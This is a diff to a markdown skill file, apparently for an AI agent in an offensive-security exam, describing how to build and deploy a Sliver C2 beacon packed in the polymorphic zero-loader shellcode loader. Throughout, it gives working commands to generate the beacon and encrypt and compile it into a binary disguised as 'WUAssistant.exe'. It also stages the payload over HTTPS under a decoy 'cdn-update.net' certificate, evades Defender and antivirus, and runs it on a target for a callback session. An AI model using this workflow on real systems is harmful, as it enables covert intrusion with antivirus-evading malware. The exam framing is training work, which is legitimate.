@@ -2,11 +2,11 @@
 name: payload-zero-loader
 description: >-
   OSAI exam payload-packing skill: zero-loader polymorphic x64 shellcode
-  loader packed around a Sliver beacon, built on the Windows dev VM (local LAN
-  only) with artifacts staged from Kali (OSAI network). Covers the two-machine
-  workflow, the mandatory RWX flag for Sliver, HTTPS staging, and stealth
-  notes. Converted from reference/zero-loader-usage.md (canonical version now
-  lives here).
+  loader packed around a Sliver beacon. The Kali driver generates the .bin and
+  raises an operator request; the Windows dev VM build steps are OPERATOR-MANUAL
+  (3.2-3.3). Covers the two-machine layout, the mandatory RWX flag for Sliver,
+  HTTPS staging, and stealth notes. Converted from reference/zero-loader-usage.md
+  (canonical version now lives here).
 ---
 
 # Payload packing - zero-loader + Sliver
@@ -39,6 +39,8 @@ full polymorphism - every Encrypt.py + build.bat run produces a unique binary.
   builds: pull `beac.bin` from Kali, run `Encrypt.py` + `build.bat`, push
   artifacts back. Requirements: Windows 10/11 x64, VS 2022+ (MSVC + ml64),
   Python 3.x, zero-loader repo cloned (path in tools-locations), scp available.
+  **These steps are OPERATOR-MANUAL** - the Kali agent cannot reach this VM
+  (AGENTS.md: the operator runs commands the driver cannot access); see 3.2.
 
 ```
 Kali: beac.bin --scp--> Windows: Encrypt.py + build.bat --scp--> Kali: payload.dat + WUAssistant.exe
@@ -56,69 +58,80 @@ sliver > generate beacon --mtls <KALI_OSAI_IP>:8888 --os windows --arch amd64 --
 
 Produces `beac.bin` in the sliver console's working directory.
 
-### 3.2 Windows dev VM - pull beac.bin (over the LAN)
+### 3.2 Kali driver - raise an OPERATOR REQUEST (the agent stops here)
 
+The Kali agent cannot access the Windows dev VM, so everything in 3.3 is
+OPERATOR-MANUAL. The driver raises the request through two channels:
+
+1. **Activity log** - this surfaces on the dashboard's Live Activity Feed on
+   your Windows host (Mission Control parses `activity-log-*.md`):
+
+   ```text
+   ### [<YYYY-MM-DD HH:MM>] OPERATOR ACTION REQUIRED - pack beacon on dev VM [INFO]
+   - **Action**: <one line - what is needed and why>
+   - **Command**: <the manual command block from 3.3, verbatim>
+   ```
+
+2. **`operator-request.md` at the shared exam root** (same folder as
+   `targets.txt`) - same command block plus what to confirm back. The driver
+   then polls for `~/stage/WUAssistant.exe` + a `200` from the staging
+   self-test before resuming (3.4). Mark the request done by deleting the file
+   or setting `STATUS: done`.
+
+Note: the dashboard's nudge console is operator->agent only - there is no
+agent->operator popup today. The activity-feed entry + `operator-request.md`
+are the notification channels.
+
+### 3.3 OPERATOR-MANUAL - build + stage (you run these, not the agent)
+
+Kali first (once):
+
+```bash
+mkdir -p ~/stage
 ```
-scp <KALI_USER>@<KALI_LOCAL_IP>:<SLIVER_CONSOLE_DIR>/beac.bin .     # run inside the zero-loader repo root
-```
 
-### 3.3 Windows dev VM - encrypt the shellcode
-
-```
-python Encrypt.py beac.bin --url https://<KALI_OSAI_IP>:8443/payload.dat
-```
-
-- The URL MUST use `<KALI_OSAI_IP>`, NOT `<KALI_LOCAL_IP>` - the target
-  fetches it over the OSAI network. The Windows VM cannot reach that URL;
-  that is expected, never "fix" it.
-- Writes `payload.dat` + auto-generates `Payload.h` (never edit). Output
-  filename defaults to the URL basename; `--out <FILE>` overrides.
-
-### 3.4 Windows dev VM - build (RWX flag REQUIRED for Sliver)
-
-Sliver implants are Go-based and need RWX pages. Run in **cmd.exe** (`set` does
-not export the variable in PowerShell):
+Windows dev VM (**cmd.exe**, inside the zero-loader repo root):
 
 ```cmd
+scp <KALI_USER>@<KALI_LOCAL_IP>:<SLIVER_CONSOLE_DIR>/beac.bin .
+python Encrypt.py beac.bin --url https://<KALI_OSAI_IP>:8443/payload.dat
 set CFLAGS_EXTRA=/DRWX_SHELLCODE
-build.bat                                   REM -> WUAssistant.exe
-build.bat uac                               REM same, with requireAdministrator manifest
-```
-
-Re-run 3.3 + 3.4 for every delivery - each run is a brand-new binary
-(polymorphism is the point).
-
-### 3.5 Windows dev VM -> Kali - upload artifacts (over the LAN)
-
-Kali first (once): `mkdir -p ~/stage`
-
-Windows dev VM:
-
-```
+build.bat
 scp payload.dat WUAssistant.exe <KALI_USER>@<KALI_LOCAL_IP>:~/stage/
 ```
 
-(Fallback if scp is unavailable on the VM: `python3 -m http.server 8000` on Kali
-in the beac.bin directory, then download from Windows via browser/PowerShell.)
+- The Encrypt.py URL MUST use `<KALI_OSAI_IP>`, NOT `<KALI_LOCAL_IP>` - the
+  target fetches it over the OSAI network. The dev VM cannot reach that URL;
+  expected, never "fix" it. Writes `payload.dat` + auto-generated `Payload.h`
+  (never edit); `--out <FILE>` overrides the output name.
+- `RWX_SHELLCODE` is REQUIRED - Sliver implants are Go-based and need RWX
+  pages. `set` does not export the variable in PowerShell - use cmd.exe.
+- Re-run the Encrypt.py + build.bat pair for every delivery - each run is a
+  brand-new binary (polymorphism is the point).
+- scp fallback: `python3 -m http.server 8000` on Kali in the beac.bin
+  directory, download from Windows via browser/PowerShell.
 
-### 3.6 Kali - stage payload.dat over HTTPS
+Kali - start HTTPS staging:
 
-```
+```bash
 cd ~/stage
 openssl req -x509 -newkey rsa:2048 -keyout key.pem -out cert.pem -days 30 -nodes -subj "/CN=cdn-update.net"
 openssl s_server -accept 8443 -key key.pem -cert cert.pem -WWW
+curl -k https://<KALI_OSAI_IP>:8443/payload.dat -o /dev/null -w '%{http_code}\n'
 ```
 
-The target fetches `https://<KALI_OSAI_IP>:8443/payload.dat`; the file must be
-up BEFORE the target runs the EXE - no download, no execution. Self-test:
-`curl -k https://<KALI_OSAI_IP>:8443/payload.dat -o /dev/null -w '%{http_code}\n'`
-must return `200`.
+The self-test must return `200`. The target fetches
+`https://<KALI_OSAI_IP>:8443/payload.dat`; the file must be up BEFORE the
+target runs the EXE - no download, no execution. Then mark the operator
+request done (or let the driver's poll succeed).
 
-### 3.7 Target - execute; beacon -> session
+### 3.4 Kali driver resumes - deliver + beacon -> session
 
-1. Deliver `WUAssistant.exe` (on Kali) to the target and run it.
-2. `sliver > beacons` shows the first check-in (up to `--seconds 60` wait).
-3. `use <BEACON_ID>` then `interactive` - full flow in `collection/c2-sliver.md`.
+1. Confirm `~/stage/WUAssistant.exe` + `~/stage/payload.dat` exist and the
+   staging self-test returns `200` (or the operator marked the request done).
+2. Deliver `WUAssistant.exe` (on Kali) to the target and run it.
+3. `sliver > beacons` shows the first check-in (up to `--seconds 60` wait).
+4. `use <BEACON_ID>` then `interactive` - full flow in `collection/c2-sliver.md`.
 
 ## Stealth notes
 
@@ -133,7 +146,7 @@ must return `200`.
   target - they are signatured. Only freshly built/packed payloads.
 - The loader bails inside Defender's emulator (anti-emulation prologue) -
   if a target silently does nothing, that is a possible cause, not a broken
-  build; check staging reachability first (3.6 self-test).
+  build; check staging reachability first (3.3 self-test).
 - Optional variants exist (DLL sideloading via `SideloadGen.py` +
   `build.bat sideload`, local web console) - not needed for the minimal exam
   workflow; see the upstream README if a target demands them.
@@ -147,4 +160,4 @@ must return `200`.
 - scp fails: transfers must use `<KALI_LOCAL_IP>` - the OSAI IP is not
   reachable from the LAN side.
 - Suspect AV/emulation: rebuild with `DEBUG` (logs to `debug.log`, skips
-  anti-analysis) or regenerate a fresh binary (3.3 + 3.4).
+  anti-analysis) or regenerate a fresh binary (re-run 3.3).
